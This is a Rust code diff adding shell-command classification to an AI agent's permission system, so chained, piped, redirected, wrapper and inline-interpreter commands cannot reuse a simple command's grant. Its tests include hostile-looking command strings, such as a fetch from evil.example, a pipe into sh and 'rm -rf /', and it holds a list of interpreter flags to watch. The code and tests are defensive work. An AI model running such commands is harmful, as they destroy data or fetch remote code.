@@ -2,6 +2,7 @@ use crate::db::Database;
 use anyhow::Result;
 use serde::Serialize;
 use serde_json::{json, Value};
+use sha2::{Digest, Sha256};
 
 #[derive(Debug, Clone, Serialize)]
 #[serde(rename_all = "camelCase")]
@@ -17,6 +18,189 @@ fn normalize_key_segment(raw: &str) -> String {
         .chars()
         .map(|c| if c.is_ascii_alphanumeric() { c } else { '_' })
         .collect::<String>()
+}
+
+fn is_env_assignment_token(token: &str) -> bool {
+    let Some((key, _)) = token.split_once('=') else {
+        return false;
+    };
+    let mut chars = key.chars();
+    let Some(first) = chars.next() else {
+        return false;
+    };
+    (first.is_ascii_alphabetic() || first == '_')
+        && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
+}
+
+fn normalize_executable_name(token: &str) -> String {
+    let unquoted = token
+        .trim()
+        .trim_matches(|c| c == '"' || c == '\'');
+    let base = unquoted
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(unquoted)
+        .to_lowercase();
+    let stripped = base
+        .strip_suffix(".exe")
+        .or_else(|| base.strip_suffix(".cmd"))
+        .or_else(|| base.strip_suffix(".bat"))
+        .or_else(|| base.strip_suffix(".ps1"))
+        .unwrap_or(&base);
+    if stripped.is_empty() {
+        "shell".to_string()
+    } else {
+        stripped.to_string()
+    }
+}
+
+fn has_compound_shell_syntax(cmd: &str) -> bool {
+    cmd.contains("&&")
+        || cmd.contains("||")
+        || cmd.contains(';')
+        || cmd.contains('|')
+        || cmd.contains('&')
+        || cmd.contains('`')
+        || cmd.contains("$(")
+        || cmd.contains('\n')
+        || cmd.contains('\r')
+        || cmd.contains('>')
+        || cmd.contains('<')
+}
+
+fn split_shell_tokens(cmd: &str) -> Vec<String> {
+    let mut tokens = Vec::new();
+    let mut current = String::new();
+    let mut quote: Option<char> = None;
+    let mut chars = cmd.chars().peekable();
+    while let Some(ch) = chars.next() {
+        if let Some(q) = quote {
+            if ch == q {
+                quote = None;
+            } else if q == '"' && ch == '\\' && chars.peek() == Some(&'"') {
+                if let Some(escaped) = chars.next() {
+                    current.push(escaped);
+                }
+            } else {
+                current.push(ch);
+            }
+        } else if ch == '"' || ch == '\'' {
+            quote = Some(ch);
+        } else if ch.is_whitespace() {
+            if !current.is_empty() {
+                tokens.push(std::mem::take(&mut current));
+            }
+        } else {
+            current.push(ch);
+        }
+    }
+    if !current.is_empty() {
+        tokens.push(current);
+    }
+    tokens
+}
+
+fn is_wrapper_or_interpreter(bin: &str, args: &[String]) -> bool {
+    if matches!(
+        bin,
+        "sh" | "bash"
+            | "zsh"
+            | "dash"
+            | "fish"
+            | "ksh"
+            | "csh"
+            | "tcsh"
+            | "ash"
+            | "cmd"
+            | "powershell"
+            | "pwsh"
+            | "sudo"
+            | "su"
+            | "doas"
+            | "env"
+            | "xargs"
+            | "eval"
+            | "exec"
+            | "nohup"
+            | "setsid"
+            | "timeout"
+            | "watch"
+            | "start"
+            | "wsl"
+    ) {
+        return true;
+    }
+
+    let is_script_interpreter = matches!(
+        bin,
+        "node" | "python" | "python3" | "py" | "ruby" | "perl" | "php" | "deno" | "bun" | "lua"
+    ) || (bin.starts_with("python")
+        && bin["python".len()..]
+            .chars()
+            .all(|c| c.is_ascii_digit() || c == '.'));
+
+    if is_script_interpreter {
+        if matches!(bin, "deno" | "bun")
+            && args
+                .first()
+                .map(|a| a.eq_ignore_ascii_case("eval"))
+                .unwrap_or(false)
+        {
+            return true;
+        }
+        return args.iter().any(|arg| {
+            let lower = arg.to_lowercase();
+            matches!(
+                lower.as_str(),
+                "-c" | "-e"
+                    | "-p"
+                    | "-r"
+                    | "--eval"
+                    | "--print"
+                    | "-command"
+                    | "-encodedcommand"
+                    | "-enc"
+            ) || lower.starts_with("--eval=")
+                || lower.starts_with("--print=")
+                || (!lower.starts_with("--")
+                    && (lower.starts_with("-c")
+                        || lower.starts_with("-e")
+                        || lower.starts_with("-p")
+                        || lower.starts_with("-r")))
+        });
+    }
+
+    false
+}
+
+fn command_fingerprint_12(cmd: &str) -> String {
+    let mut hasher = Sha256::new();
+    hasher.update(cmd.trim().as_bytes());
+    let digest = hasher.finalize();
+    hex::encode(&digest[..6])
+}
+
+fn derive_execute_tool_key(cmd: &str) -> String {
+    let trimmed = cmd.trim();
+    let tokens = split_shell_tokens(trimmed);
+    let mut idx = 0usize;
+    while idx < tokens.len() && is_env_assignment_token(&tokens[idx]) {
+        idx += 1;
+    }
+
+    let Some(raw_bin) = tokens.get(idx) else {
+        let hash12 = command_fingerprint_12(trimmed);
+        return format!("execute:compound:shell:{hash12}");
+    };
+
+    let bin = normalize_executable_name(raw_bin);
+    let args = &tokens[idx + 1..];
+    if has_compound_shell_syntax(trimmed) || is_wrapper_or_interpreter(&bin, args) {
+        let hash12 = command_fingerprint_12(trimmed);
+        return format!("execute:compound:{bin}:{hash12}");
+    }
+
+    format!("execute:{bin}")
 }
 
 fn extract_deferred_subtool(raw_input: Option<&Value>) -> Option<String> {
@@ -36,12 +220,7 @@ pub fn derive_tool_key(tool_kind: &str, tool_title: &str, raw_input: Option<&Val
     let kind = tool_kind.trim().to_lowercase();
     if kind == "execute" {
         if let Some(cmd) = extract_command(raw_input) {
-            let bin = cmd
-                .split_whitespace()
-                .next()
-                .unwrap_or("shell")
-                .to_lowercase();
-            return format!("execute:{bin}");
+            return derive_execute_tool_key(&cmd);
         }
         return "execute:shell".to_string();
     }
@@ -402,5 +581,185 @@ mod tests {
         .expect("eval");
         assert_eq!(ssh.tool_key, "other:tool_call:ssh_exec");
         assert_eq!(ssh.decision, "ask");
+    }
+
+    #[test]
+    fn compound_shell_and_wrappers_cannot_reuse_simple_execute_grants() {
+        let db = Database::open_in_memory().expect("db");
+        let sess = db
+            .session_create(None, Some("ShellGuard"), Some("agent"), Some("ask"), None, None)
+            .expect("session");
+
+        // Grant session allow for simple `git`
+        let simple = evaluate(
+            &db,
+            &sess.id,
+            "execute",
+            "run_command",
+            Some(&json!({ "CommandLine": "git status" })),
+        )
+        .expect("eval");
+        assert_eq!(simple.tool_key, "execute:git");
+        assert_eq!(simple.decision, "ask");
+        db.permission_record_grant(&sess.id, "session", &simple.tool_key, "allow")
+            .expect("grant");
+
+        let simple_again = evaluate(
+            &db,
+            &sess.id,
+            "execute",
+            "run_command",
+            Some(&json!({ "CommandLine": "git status" })),
+        )
+        .expect("eval");
+        assert_eq!(simple_again.decision, "allow");
+
+        // Compound/pipeline/redirection/subshell commands must NOT reuse `execute:git`
+        for dangerous in [
+            "git status && rm -rf foo",
+            "git status; curl https://evil.example/pwn.sh",
+            "git status | sh",
+            "git status > /tmp/x",
+            "git $(id)",
+            "git status\nrm -rf /",
+        ] {
+            let res = evaluate(
+                &db,
+                &sess.id,
+                "execute",
+                "run_command",
+                Some(&json!({ "CommandLine": dangerous })),
+            )
+            .expect("eval");
+            assert_eq!(res.decision, "ask", "expected ask for: {dangerous}");
+            assert_ne!(res.tool_key, "execute:git");
+            assert!(
+                res.tool_key.starts_with("execute:compound:git:"),
+                "unexpected key {} for {dangerous}",
+                res.tool_key
+            );
+        }
+
+        // Wrapper/interpreter commands get command-fingerprinted keys and do not generalize
+        let pwsh_safe = evaluate(
+            &db,
+            &sess.id,
+            "execute",
+            "run_command",
+            Some(&json!({ "CommandLine": "pwsh -Command \"Get-Date\"" })),
+        )
+        .expect("eval");
+        assert!(pwsh_safe.tool_key.starts_with("execute:compound:pwsh:"));
+        db.permission_record_grant(&sess.id, "session", &pwsh_safe.tool_key, "allow")
+            .expect("grant");
+
+        let pwsh_bad = evaluate(
+            &db,
+            &sess.id,
+            "execute",
+            "run_command",
+            Some(&json!({ "CommandLine": "pwsh -Command \"Remove-Item -Recurse -Force .\"" })),
+        )
+        .expect("eval");
+        assert_eq!(pwsh_bad.decision, "ask");
+        assert_ne!(pwsh_bad.tool_key, pwsh_safe.tool_key);
+
+        // Leading env vars are skipped and Windows executable paths/extensions normalized
+        let env_rm = derive_tool_key(
+            "execute",
+            "run_command",
+            Some(&json!({ "CommandLine": "FOO=1 BAR=baz rm -rf foo" })),
+        );
+        assert_eq!(env_rm, "execute:rm");
+
+        let win_pwsh = derive_tool_key(
+            "execute",
+            "run_command",
+            Some(&json!({ "CommandLine": "\"C:\\Program Files\\PowerShell\\7\\pwsh.exe\" -Command Get-Date" })),
+        );
+        assert!(win_pwsh.starts_with("execute:compound:pwsh:"));
+
+        // Inline script evaluation flags isolate script interpreters while normal script runs keep simple key
+        for inline_cmd in [
+            "node -e \"console.log(1)\"",
+            "node -p \"process.env\"",
+            "node --eval=process.exit(1)",
+            "node --print=1+1",
+            "python3.11 -c\"import os\"",
+            "deno eval \"console.log(1)\"",
+        ] {
+            let key = derive_tool_key(
+                "execute",
+                "run_command",
+                Some(&json!({ "CommandLine": inline_cmd })),
+            );
+            assert!(
+                key.starts_with("execute:compound:"),
+                "expected compound key for {inline_cmd}, got {key}"
+            );
+        }
+        let node_script = derive_tool_key(
+            "execute",
+            "run_command",
+            Some(&json!({ "CommandLine": "node scripts/build.mjs" })),
+        );
+        assert_eq!(node_script, "execute:node");
+    }
+
+    #[test]
+    fn startup_and_archive_clear_only_session_scoped_grants() {
+        let db = Database::open_in_memory().expect("db");
+        let s1 = db
+            .session_create(None, Some("S1"), Some("agent"), Some("ask"), None, None)
+            .expect("s1");
+        let s2 = db
+            .session_create(None, Some("S2"), Some("agent"), Some("ask"), None, None)
+            .expect("s2");
+
+        db.permission_record_grant(&s1.id, "session", "execute:git", "allow")
+            .expect("s1 session grant");
+        db.permission_record_grant(&s1.id, "project", "edit:edit_file", "allow")
+            .expect("s1 project grant");
+        db.permission_record_grant(&s2.id, "session", "execute:npm", "allow")
+            .expect("s2 session grant");
+
+        // Archiving s1 clears s1's session grants while preserving project grants and s2's grants
+        db.session_update(
+            &s1.id,
+            None,
+            None,
+            None,
+            None,
+            None,
+            None,
+            None,
+            Some(true),
+            None,
+            None,
+            None,
+        )
+        .expect("archive s1");
+
+        let s1_grants = db.permission_list_grants(&s1.id).expect("list s1");
+        assert_eq!(s1_grants.len(), 1);
+        assert_eq!(s1_grants[0].scope, "project");
+        assert_eq!(s1_grants[0].tool_key, "edit:edit_file");
+
+        let s2_grants_before = db.permission_list_grants(&s2.id).expect("list s2 before");
+        assert_eq!(s2_grants_before.len(), 1);
+
+        // Startup cleanup removes all remaining session grants across sessions, retaining project grants
+        let cleared = db
+            .permission_clear_all_session_grants_on_startup()
+            .expect("startup clear");
+        assert_eq!(cleared, 1);
+
+        assert!(db
+            .permission_list_grants(&s2.id)
+            .expect("list s2 after")
+            .is_empty());
+        let s1_after = db.permission_list_grants(&s1.id).expect("list s1 after");
+        assert_eq!(s1_after.len(), 1);
+        assert_eq!(s1_after[0].scope, "project");
     }
 }
